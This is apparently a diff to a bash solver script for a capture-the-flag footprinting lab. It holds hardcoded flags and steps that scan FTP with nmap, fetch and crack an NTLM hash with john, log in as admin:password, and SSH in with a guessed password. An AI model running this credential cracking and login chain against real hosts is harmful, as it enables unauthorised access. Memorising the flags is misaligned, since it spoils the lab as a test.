@@ -1,8 +1,11 @@
 #!/bin/bash
 set -euo pipefail
 HOST="${TARGET_HOST:?TARGET_HOST is required}"
+tmp="$(mktemp -d)"
+trap 'rm -rf "$tmp"' EXIT
 
 FTP_FLAG='TTP{footprinting_ftp_4a91c2}'
+FTP_PRIVATE_FLAG='TTP{footprinting_ftp_private_9f2c1a}'
 SSH_FLAG='TTP{footprinting_ssh_5e21a8}'
 DNS_FLAG='TTP{footprinting_dns_6f31c9}'
 SMB_FLAG='TTP{footprinting_smb_7b20d1}'
@@ -24,9 +27,27 @@ FINGER_FLAG='TTP{footprinting_finger_3d91a7}'
 RADIUS_FLAG='TTP{footprinting_radius_6b20d4}'
 IRC_FLAG='TTP{footprinting_irc_8a41d2}'
 
+ftp_scan="$(nmap -Pn -n -sV --version-light -p 21 "$HOST")"
+grep -Eq '21/tcp[[:space:]]+open[[:space:]]+ftp[[:space:]]+vsftpd 3\\.0\\.3' <<<"$ftp_scan"
+echo "PASS FTP: Nmap service and version identification"
+
 ftp_listing="$(curl --fail --silent --show-error "ftp://${HOST}/public/")"
 grep -Fq "$FTP_FLAG" <<<"$ftp_listing"
 echo "PASS FTP: anonymous directory enumeration"
+
+curl --fail --silent --show-error --user 'anonymous:anonymous' "ftp://${HOST}/public/legacy-admin.ntlm" -o "$tmp/legacy-admin.ntlm"
+john --format=NT --pot="$tmp/john.pot" --wordlist=/usr/local/share/footprinting-ftp-wordlist.txt "$tmp/legacy-admin.ntlm" >/dev/null 2>&1
+john_show="$(john --show --pot="$tmp/john.pot" --format=NT "$tmp/legacy-admin.ntlm")"
+grep -Fq 'password' <<<"$john_show"
+echo "PASS FTP: NTLM hash identification and offline password recovery"
+
+ftp_private_output="$(curl --fail --silent --show-error --user 'admin:password' "ftp://${HOST}/private/quarterly-archive.txt")"
+grep -Fq "$FTP_PRIVATE_FLAG" <<<"$ftp_private_output"
+if curl --silent --show-error --user 'admin:password' -T /dev/null "ftp://${HOST}/private/write-check.txt" >/dev/null 2>&1; then
+  echo "FTP private archive unexpectedly permits writes." >&2
+  exit 1
+fi
+echo "PASS FTP: authenticated private archive read and write-boundary verification"
 
 ssh_output="$(sshpass -p '123456' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PreferredAuthentications=password -o PubkeyAuthentication=no "test@${HOST}" 'cat connection-notes.txt')"
 grep -Fq "$SSH_FLAG" <<<"$ssh_output"
@@ -44,8 +65,6 @@ rsync_output="$(rsync --list-only "rsync://${HOST}/releases/")"
 grep -Fq "$RSYNC_FLAG" <<<"$rsync_output"
 echo "PASS rsync: module listing"
 
-tmp="$(mktemp -d)"
-trap 'rm -rf "$tmp"' EXIT
 (
   cd "$tmp"
   tftp "$HOST" -c get network.cfg
